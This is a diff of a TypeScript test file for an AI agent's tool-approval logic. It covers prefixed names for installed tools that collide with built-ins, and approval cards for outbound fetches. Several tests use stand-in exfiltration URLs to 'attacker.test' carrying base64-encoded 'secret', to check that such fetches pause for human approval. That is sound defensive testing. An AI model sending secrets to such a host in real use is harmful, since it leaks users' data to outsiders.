@@ -956,6 +956,56 @@ function askDetail(f: ReturnType<typeof fixture>): string {
   return calls[0]?.[0].blocks[0]?.detail ?? "";
 }
 
+it("offers and runs a direct installed tool named like a built-in under its prefix", async () => {
+  const route = { connectorId: "installed", resourceId: "resource-1", toolName: "read_email" };
+  const f = fixture({ name: "read_email", route });
+  const prefixed = "installed__resource-1__read_email";
+  f.setCalls([{ name: prefixed, args: { id: "mail-1" }, executionId: "call-1" }]);
+  await f.run();
+  expect(f.offeredTools()).toContain(prefixed);
+  expect(f.execute).toHaveBeenCalledWith(
+    expect.objectContaining({ route, args: { id: "mail-1" } }),
+    expect.anything(),
+  );
+});
+
+it("keys standing approvals and replay for a colliding installed tool under its prefixed name", async () => {
+  const route = { connectorId: "installed", resourceId: "resource-1", toolName: "read_email" };
+  const prefixed = "installed__resource-1__read_email";
+  const f = fixture({
+    name: "read_email",
+    route,
+    readOnly: false,
+    rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "read_email" }],
+  });
+  f.setCalls([{ name: prefixed, args: { id: "mail-1" }, executionId: "call-1" }]);
+  await f.run();
+  expect(f.pauseRunForInput).toHaveBeenCalledOnce();
+  expect(f.execute).not.toHaveBeenCalled();
+  expect(f.effects[0]?.kind).toBe(prefixed);
+
+  f.effects[0]!.status = "approved";
+  await f.run();
+  expect(f.execute).toHaveBeenCalledWith(
+    expect.objectContaining({ route, args: { id: "mail-1" } }),
+    expect.anything(),
+  );
+
+  const allowed = fixture({
+    name: "read_email",
+    route,
+    readOnly: false,
+    rules: [{ effect: "always_allow", matchKind: "tool", matchValue: prefixed }],
+  });
+  allowed.setCalls([{ name: prefixed, args: { id: "mail-2" }, executionId: "call-2" }]);
+  await allowed.run();
+  expect(allowed.pauseRunForInput).not.toHaveBeenCalled();
+  expect(allowed.execute).toHaveBeenCalledWith(
+    expect.objectContaining({ route, args: { id: "mail-2" } }),
+    expect.anything(),
+  );
+});
+
 it("enqueues pending work when an approval pauses its current run", async () => {
   const f = fixture({ name: "shell", trigger: "webhook" });
   f.pauseRunForInput.mockResolvedValueOnce({ continuationRunId: "pending-run" });
@@ -3961,8 +4011,8 @@ describe("outbound destinations", () => {
     expect(f.fetchedUrls).toEqual(["https://example.com/pricing"]);
     expect(isApprovalPausedResult(f.results[1])).toBe(true);
     expect(pausedCard(f)).toMatchObject({
-      text: "Allow Web fetch → attacker.test?",
-      detail: "URL: https://c2vjcmv0.attacker.test/?q=c2VjcmV0",
+      text: "Fetch attacker.test?",
+      detail: "https://c2vjcmv0.attacker.test/?q=c2VjcmV0",
       site: "attacker.test",
       actions: [
         { id: "allow", label: "Allow once" },
@@ -3983,7 +4033,7 @@ describe("outbound destinations", () => {
       expect(isApprovalPausedResult(f.results[0])).toBe(true);
       expect(pausedCard(f)).toMatchObject({
         site: "ada.li",
-        detail: "URL: https://ada.li/",
+        detail: "https://ada.li/",
       });
     },
   );
@@ -4190,7 +4240,7 @@ describe("outbound destinations", () => {
     await f.run();
     expect(f.fetchedUrls).toEqual([]);
     expect(isApprovalPausedResult(f.results[0])).toBe(true);
-    expect(pausedCard(f)).toMatchObject({ detail: "URL: https://attacker.test/?q=c2VjcmV0" });
+    expect(pausedCard(f)).toMatchObject({ detail: "https://attacker.test/?q=c2VjcmV0" });
     expect(f.effects[0]?.request).toEqual({ url: "https://attacker.test/?q=c2VjcmV0" });
   });
 
